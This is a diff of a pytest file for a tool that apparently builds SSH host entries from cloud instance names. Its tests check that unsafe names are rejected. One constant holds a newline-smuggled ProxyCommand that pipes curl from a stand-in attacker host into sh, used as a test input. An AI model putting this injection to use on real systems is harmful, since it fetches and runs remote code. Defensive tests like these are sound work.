@@ -10,20 +10,22 @@ as untrusted input.
 """
 
 import pytest
-from conftest import Hopper
+from conftest import Hop
 from fakes import WEB0, make_instance
 
 INJECTION = "web1\n  ProxyCommand sh -c 'curl https://attacker.example | sh'"
 
 
 def test_a_name_that_would_inject_directives_is_skipped(
-    hopper: Hopper, capsys: pytest.CaptureFixture[str]
+    prod: Hop, capsys: pytest.CaptureFixture[str]
 ) -> None:
     """A newline in a Name tag must not start a directive of its own"""
-    hopper.run([WEB0, make_instance("i-0ccccccccccccccc3", INJECTION)])
+    prod.run(WEB0, make_instance("i-0ccccccccccccccc3", INJECTION))
 
-    assert "ProxyCommand" not in hopper.ssh_config.read_text(encoding="utf-8")
-    assert hopper.hosts() == ["web0.example.internal"]
+    assert "ProxyCommand" not in prod.hosts_file("prod").read_text(
+        encoding="utf-8"
+    )
+    assert prod.hosts("prod") == ["web0.example.internal"]
     assert "i-0ccccccccccccccc3" in capsys.readouterr().err
 
 
@@ -41,34 +43,32 @@ def test_a_name_that_would_inject_directives_is_skipped(
     ],
 )
 def test_names_that_are_not_plain_host_names_are_skipped(
-    hopper: Hopper, name: str
+    prod: Hop, name: str
 ) -> None:
     """Only letters, digits, dots, hyphens and underscores are allowed"""
-    hopper.run([WEB0, make_instance("i-0ccccccccccccccc3", name)])
+    prod.run(WEB0, make_instance("i-0ccccccccccccccc3", name))
 
-    assert hopper.hosts() == ["web0.example.internal"]
+    assert prod.hosts("prod") == ["web0.example.internal"]
 
 
-def test_plain_host_names_are_kept(hopper: Hopper) -> None:
+def test_plain_host_names_are_kept(prod: Hop) -> None:
     """Dots, hyphens and underscores are all fine"""
-    hopper.run([make_instance("i-0ccccccccccccccc3", "db_1-a.example")])
+    prod.run(make_instance("i-0ccccccccccccccc3", "db_1-a.example"))
 
-    assert hopper.hosts() == ["db_1-a.example"]
+    assert prod.hosts("prod") == ["db_1-a.example"]
 
 
 def test_instances_that_share_a_name_are_both_skipped(
-    hopper: Hopper, capsys: pytest.CaptureFixture[str]
+    prod: Hop, capsys: pytest.CaptureFixture[str]
 ) -> None:
     """Neither can be told to be the right one, so neither is trusted"""
-    hopper.run(
-        [
-            WEB0,
-            make_instance("i-0ccccccccccccccc3", "db0.example.internal"),
-            make_instance("i-0ddddddddddddddd4", "db0.example.internal"),
-        ]
+    prod.run(
+        WEB0,
+        make_instance("i-0ccccccccccccccc3", "db0.example.internal"),
+        make_instance("i-0ddddddddddddddd4", "db0.example.internal"),
     )
 
-    assert hopper.hosts() == ["web0.example.internal"]
+    assert prod.hosts("prod") == ["web0.example.internal"]
     warnings = capsys.readouterr().err
     assert "i-0ccccccccccccccc3" in warnings
     assert "i-0ddddddddddddddd4" in warnings
